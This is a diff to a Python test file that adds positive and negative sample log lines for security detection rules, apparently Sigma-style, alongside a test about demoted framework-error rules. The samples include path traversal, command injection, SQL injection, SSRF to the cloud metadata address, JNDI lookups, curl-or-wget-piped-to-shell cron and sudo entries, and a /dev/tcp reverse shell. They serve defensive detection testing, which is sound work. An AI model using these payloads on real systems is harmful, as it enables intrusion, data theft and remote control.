@@ -108,6 +108,61 @@ def read(rows):
     return X._read_piece("c", "r", text, lambda *a, **k: None, use_model=False)[0]
 
 
+get = lambda path, status=200, **k: ingress("GET", path, status, **k)  # noqa: E731
+post = lambda path, status=200, **k: ingress("POST", path, status, **k)  # noqa: E731
+log = lambda program, text: f"Dec 20 10:05:00 web1 {program}: {text}"  # noqa: E731
+falco = lambda level: f"10:05:00.123456789: {level} A shell was spawned in a container (user=root container=ab12 shell=bash)"  # noqa: E731
+RULES.update({
+    # Web: the same request that was refused is the everyday example, next to an ordinary one that looks like it
+    "System File Asked For in a Web Request, Answered": ([get("/d?f=../../../../etc/passwd"), get("/cgi-bin/.%2e/.%2e/bin/sh"), get("/d?f=/proc/self/environ")],
+                                                         [get("/d?f=../../../../etc/passwd", 404), get("/docs/..%2fimages/a.png"), get("/docs/etc/hosts-and-names")]),
+    "File With Secrets Served by the Web Server": ([get("/.env"), get("/.git/config"), get("/old/db_backup.sql.gz")], [get("/.env", 404), get("/environment"), get("/help/backup.html")]),
+    "Shell Command in a Web Request, Answered": ([get("/ping?ip=192.0.2.1;cat%20/etc/hosts"), get("/ping?ip=$(id)")], [get("/ping?ip=192.0.2.1;id", 403), get("/api/orders?id=7&cat=2;sort"), get("/s?q=a|b;identity=5")]),
+    "Web Shell Command, Answered": ([get("/x.php?cmd=whoami"), get("/a.jsp?c=ls%20-la")], [get("/x.php?cmd=whoami", 404), get("/x.php?type=dir&id=5"), get("/search?q=whoami")]),
+    "Script Called in a Folder for Uploads or Pictures": ([post("/uploads/2026/a.php"), get("/aspnet_client/x.aspx")], [get("/uploads/2026/a.png"), get("/owa/auth/logon.aspx"), get("/uploads/a.php", 404), get("/files/report.php?id=2")]),
+    "Exchange's Inner Pages Reached Through Autodiscover": ([get("/autodiscover/autodiscover.json?@x.example/powershell/")], [get("/autodiscover/autodiscover.json?Email=bob@example.org&Protocol=EWS"), get("/autodiscover/autodiscover.json?@x.example/mapi/", 401)]),
+    "Script File Written Through the Web Server": ([ingress("PUT", "/a.jsp/", 201)], [ingress("PUT", "/a.jsp", 403), ingress("PUT", "/files/a.png", 201), post("/a.jsp")]),
+    "Application Deployed Through the Tomcat Manager": ([post("/manager/html/upload")], [get("/manager/html"), post("/manager/html/upload", 401)]),
+    "Memory or Commands Reached Through a Debug Page": ([get("/actuator/heapdump"), get("/debug/pprof/heap")], [get("/actuator/heapdump", 404), get("/actuator/health")]),
+    "Settings of the Server Shown to a Public Address": ([get("/actuator/env"), get("/_cat/indices")], [get("/actuator/env", ip="10.0.0.5"), get("/actuator/env", 401), get("/actuator/health")]),
+    "Cloud Metadata Address in a Web Request, Answered": ([get("/f?u=http://169.254.169.254/latest/meta-data/")], [get("/f?u=http://169.254.169.254/latest/meta-data/", 400), get("/f?u=https://shop.example.com/")]),
+    "Code Injection Text in a Web Request, Answered": ([get("/f?u=php://filter/resource=index.php"), post("/vendor/phpunit/src/Util/PHP/eval-stdin.php")], [get("/f?u=php://input", 403), get("/docs/runtime"), get("/s?q=evaluation(5)")]),
+    "Database Read or Delay in a Web Request, Answered": ([get("/i?id=1%27%20UNION%20SELECT%201,2--"), get("/i?id=1%20and%20sleep(5)")], [get("/i?id=1%27%20UNION%20SELECT%201,2--", 403), get("/s?q=select+a+union"), get("/s?q=better+sleep")]),
+    "WordPress Theme, Plugin or File Changed Through the Site": ([post("/wp-admin/update.php?action=upload-plugin")], [get("/wp-admin/plugins.php"), post("/wp-admin/update.php?action=upload-plugin", 403)]),
+    "Many Calls to WordPress XML-RPC From One Address": (many(60, lambda i: post("/xmlrpc.php", at=i)), many(20, lambda i: post("/xmlrpc.php", at=i))),
+    "Many Names of Secret Files Tried by One Address": ([get(f"/{d}/.env", 404, at=i) for i, d in enumerate("abcdefghijkl")], many(30, lambda i: get("/.env", 404, at=i))),
+    # Errors of applications
+    "Database Error Around Injected Text": (["ERROR: You have an error in your SQL syntax near '1' UNION SELECT 1,2,3-- ' at line 1"], ["You have an error in your SQL syntax; use near 'LIMIT 10' at line 1", "SELECT a FROM b UNION SELECT c FROM d"]),
+    "Java Program Opened a Name From a Visitor's Text": (["WARN Error looking up JNDI resource [ldap://192.0.2.9/a]. javax.naming.CommunicationException"], ["javax.naming.NamingException: Name jdbc/shop is not bound in this Context"]),
+    "Known Attack Classes in a Deserialisation Error": (["java.io.InvalidClassException: filter status: REJECTED org.apache.commons.collections.functors.InvokerTransformer"], ["java.lang.ClassNotFoundException: com.example.shop.Order"]),
+    "Program Start in a Template or Expression Error": (["freemarker.core.TemplateException: failed at ${x.getClass().forName('java.lang.Runtime')}"], ["SpelEvaluationException: EL1008E: Property or field 'x' cannot be found", "jinja2.exceptions.UndefinedError: 'user' is undefined"]),
+    "Application Failed to Start a Shell or Download Program": (['java.io.IOException: Cannot run program "curl": error=2, No such file or directory'], ['java.io.IOException: Cannot run program "ffmpeg": error=2', "Error: spawn convert ENOENT"]),
+    "Outside File Asked For in an XML Document": (['SAXParseException; External Entity: Failed to read external document \'passwd\''], ["org.xml.sax.SAXParseException; lineNumber: 1; Content is not allowed in prolog."]),
+    "PHP Error Inside Text That Ran as Program": (["PHP Warning:  system(): Cannot execute in /var/www/a.php(3) : eval()'d code on line 1"], ["PHP Warning:  Undefined variable $x in /var/www/a.php on line 3"]),
+    # Linux
+    "Root Signed In by Password From a Public Address": ([log("sshd[8]", f"Accepted password for root from {BAD} port 4711 ssh2")], [
+        log("sshd[8]", "Accepted password for root from 10.0.0.5 port 4711 ssh2"), log("sshd[8]", f"Accepted publickey for root from {BAD} port 4711 ssh2"), log("sshd[8]", f"Failed password for root from {BAD} port 4711 ssh2")]),
+    "Service Account Signed In Through SSH": ([log("sshd[8]", f"Accepted publickey for www-data from {BAD} port 4711 ssh2")], [log("sshd[8]", f"Accepted publickey for bob from {BAD} port 4711 ssh2"), log("sshd[8]", f"Failed password for mysql from {BAD} port 1 ssh2")]),
+    "User Added to a Group That Is Administrator": ([log("usermod[9]", "add 'support' to group 'sudo'")], [log("usermod[9]", "add 'support' to group 'users'")]),
+    "Password of Root Changed": ([log("passwd[9]", "pam_unix(passwd:chauthtok): password changed for root")], [log("passwd[9]", "pam_unix(passwd:chauthtok): password changed for bob")]),
+    "Download Piped to a Shell by sudo or cron": ([log("CRON[2]", "(root) CMD (curl -s http://192.0.2.9/x.sh | bash)"), log("sudo", "bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/bin/bash -c wget -qO- http://192.0.2.9/x | sh")], [
+        log("CRON[2]", "(root) CMD (curl -s https://shop.example.com/health > /dev/null)"), log("sudo", "bob : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/apt update"), log("sudo", "bob : USER=root ; COMMAND=/bin/sh -c curl -fsSL https://get.docker.com | sh")]),
+    "Reverse Shell in a Log Line": (["bash -i >& /dev/tcp/192.0.2.9/4242 0>&1"], ["/bin/bash -l", "nc -z db 5432"]),
+    "Protection or Log Service Removed": (["2026-12-20 10:05:00 remove auditd:amd64 1:3.0.7-1build1 <none>"], ["2026-12-20 10:05:00 remove cowsay:all 3.03 <none>", "2026-12-20 10:05:00 upgrade auditd:amd64 1:3.0.7 1:3.0.8"]),
+    "Protection or Log Service Stopped": ([log("systemd[1]", "Stopped Security Auditing Service.")], [log("systemd[1]", "Stopped Daily apt download activities.")]),
+    "Kernel Module Without a Good Signature Loaded": ([log("kernel", "[123.4] evil: module verification failed: signature and/or required key missing - tainting kernel")], [
+        log("kernel", "[123.4] nvidia: module verification failed: signature and/or required key missing - tainting kernel"), log("kernel", "[123.4] usb 1-1: new device")]),
+    "Docker Can Be Controlled Over the Network Without a Password": ([log("dockerd[7]", 'level=info msg="API listen on [::]:2375"')], [log("dockerd[7]", 'level=info msg="API listen on /run/docker.sock"'), log("dockerd[7]", 'msg="API listen on 127.0.0.1:2375"')]),
+    "Coin Miner Output": (["net new job from 192.0.2.9:3333 diff 120001 algo rx/0 height 3012345"], ["worker 3: new job from queue mail", "accepted 5 orders"]),
+    "Command Run in a Pod Through the Kubelet": ([log("kubelet[7]", 'I1220 10:05:00.1 700 httplog.go:132] "HTTP" verb="POST" URI="/run/kube-system/web-1/web" latency="10ms" userAgent="curl/8.0" resp=200')], [
+        log("kubelet[7]", 'I1220 10:05:00.1 700 httplog.go:132] "HTTP" verb="POST" URI="/exec/shop/web-1/web" userAgent="Go-http-client/1.1" resp=101'), log("kubelet[7]", 'I1220 httplog.go:132] "HTTP" verb="GET" URI="/metrics" userAgent="curl/8.0" resp=200')]),
+    # Falco has judged already: its level is kept
+    "Falco Alert of Critical Level": ([falco("Critical")], [falco("Notice"), falco("Error")]),
+    "Falco Alert of Error or Warning Level": ([falco("Warning")], [falco("Notice")]),
+    "Falco Notice": ([falco("Notice")], [falco("Critical")]),
+})
+
+
 class Rules(unittest.TestCase):
     @classmethod
     def setUpClass(cls):
@@ -149,6 +204,15 @@ class Rules(unittest.TestCase):
             self.assertEqual(len({d["id"] for d in docs}), len(docs))
             for d in docs:
                 self.assertTrue("condition adapted" not in d["author"] or d.get("references"), d["title"])
+
+
+class Noise(unittest.TestCase):
+    def test_ordinary_errors_are_context(self):
+        """What SigmaHQ's rules for frameworks say to the name of an exception alone (config/sigma_demote.yaml)"""
+        with open(S.DEMOTE, encoding="utf-8") as f:
+            low = " ".join(yaml.safe_load(f).values())
+        for title in ("Spring Framework Exceptions", "Suspicious SQL Error Messages", "Django Framework Exceptions", "Suspicious SQL Query"):
+            self.assertIn(title, low)
 
 
 class Lines(unittest.TestCase):
